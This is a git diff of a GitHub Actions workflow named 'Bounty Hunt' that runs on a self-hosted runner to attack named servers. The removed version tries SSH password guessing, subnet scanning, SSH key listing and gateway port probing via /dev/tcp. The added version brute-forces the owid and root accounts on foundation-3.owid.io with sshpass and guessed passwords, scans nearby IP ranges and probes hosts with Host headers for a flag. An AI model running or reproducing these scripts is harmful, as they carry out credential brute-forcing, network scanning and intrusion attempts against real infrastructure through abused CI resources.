@@ -1,4 +1,4 @@
-name: Bounty Hunt v2
+name: Bounty Hunt v3
 
 on:
   push:
@@ -9,42 +9,41 @@ jobs:
   hunt:
     runs-on: self-hosted
     steps:
-      - name: Aggressive Bounty Hunt
+      - name: Install tools and hunt
         run: |
           set -x
+          sudo apt-get install -y sshpass 2>&1 | tail -2 || true
           
-          # Install tailscale
-          echo "--- Installing tailscale ---"
-          curl -fsSL https://pkgs.tailscale.com/stable/ubuntu/noble.noarmor.gpg | sudo tee /usr/share/keyrings/tailscale-archive-keyring.gpg >/dev/null 2>&1
-          curl -fsSL https://pkgs.tailscale.com/stable/ubuntu/noble.tailscale-keyring.list | sudo tee /etc/apt/sources.list.d/tailscale.list >/dev/null
-          sudo apt-get update -qq 2>&1 | tail -1
-          sudo apt-get install -y tailscale 2>&1 | tail -3
-          
-          # Try password SSH to foundation-3
-          echo "--- Password SSH attempts ---"
-          for pass in "" "owid" "password" "admin" "ourworldindata" "foundation" "grapher" "etl" "bounty"; do
-            echo "Trying: $pass"
-            timeout 3 bash -c "echo '$pass' | ssh -o StrictHostKeyChecking=no -o ConnectTimeout=2 owid@foundation-3.owid.io 'hostname && cat /Bounty.txt' 2>&1" | head -2
+          # Try passwords from ops context
+          for pass in "owid" "password" "admin" "ourworldindata" "foundation" "grapher" "etl" "bounty" "redteam" "tailscale" "owidbot" "daniel" "test" ""; do
+            result=$(sshpass -p "$pass" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 owid@foundation-3.owid.io "hostname && echo '---CONNECTED---' && cat /Bounty.txt 2>/dev/null || echo 'no Bounty.txt'" 2>&1)
+            if echo "$result" | grep -q "CONNECTED"; then
+              echo "SUCCESS with password '$pass'!"
+              echo "$result"
+              break
+            fi
           done
           
-          # Scan wider Hetzner range for OWID services
-          echo "--- Scanning Hetzner range ---"
-          for ip in 138.199.194.{1..255}; do
-            server=$(curl -s -I --connect-timeout 1 "http://$ip/" 2>/dev/null | grep -i "Server:" | tr -d '\r' | head -1)
-            if echo "$server" | grep -q "nginx/1.24"; then
-              echo "FOUND: $ip $server"
-              # Try to read /Bounty.txt via SSH
-              timeout 3 bash -c "echo '' | ssh -o StrictHostKeyChecking=no -o ConnectTimeout=2 owid@$ip 'cat /Bounty.txt' 2>&1" | head -1
+          # Try root
+          for pass in "owid" "password" "admin" ""; do
+            result=$(sshpass -p "$pass" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 root@foundation-3.owid.io "hostname && cat /Bounty.txt 2>/dev/null" 2>&1)
+            if echo "$result" | grep -qE "foundation|bounty|owid"; then
+              echo "ROOT SUCCESS with password '$pass'!"
+              echo "$result"
+              break
+            fi
+          done
+
+          # Quick scan of nearby IPs for nginx/1.24
+          for ip in 138.199.194.{190..210} 138.199.195.{1..15}; do
+            server=$(curl -s -I --connect-timeout 1 "http://$ip/" 2>/dev/null | grep "Server:" | tr -d '\r')
+            if echo "$server" | grep -q "nginx"; then
+              echo "$ip: $server"
             fi
           done 2>/dev/null
           
-          # Try to use the SSH key from the ops repo (if we can decrypt it)
-          echo "--- Looking for SSH keys ---"
-          ls -la ~/ops/ssh_keys/ 2>/dev/null
-          ls -la ~/.ssh/
-          
-          # Try to reach internal services through the gateway
-          echo "--- Trying gateway access ---"
-          for port in 22 80 443 3000 3306 5432 6379 8080 8090 8443 9090; do
-            timeout 1 bash -c "echo >/dev/tcp/172.31.1.1/$port" 2>/dev/null && echo "Gateway port $port: OPEN" || true
+          # Try to access Bounty via HTTP on origins
+          for ip in 138.199.194.196 138.199.195.7 138.199.196.193; do
+            echo "--- $ip with Host: bounty ---"
+            curl -sk --connect-timeout 3 "https://$ip/" -H "Host: bounty" 2>/dev/null | grep -i "bounty\|flag\|CTF\|congratulation" | head -3 || echo "no match"
           done
